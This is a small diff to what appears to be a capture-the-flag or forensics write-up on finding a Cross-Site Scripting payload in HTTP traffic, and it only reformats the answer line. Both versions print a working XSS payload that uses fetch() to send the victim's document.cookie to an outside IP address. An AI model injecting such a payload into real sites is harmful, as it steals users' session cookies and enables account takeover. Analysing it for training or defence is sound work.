@@ -53,11 +53,7 @@ To identify the Cross-Site Scripting (XSS) payload, we examined the HTTP traffic
 
 The investigation revealed a malicious JavaScript payload designed to extract the victim's browser cookies and transmit them to the attacker's machine.
 
-**Answer:**
-
-```javascript
-<script>fetch('http://111.224.180.128/' + document.cookie);</script>
-```
+**Answer:**`<script>fetch('http://111.224.180.128/' + document.cookie);</script>`
 
 ---
 
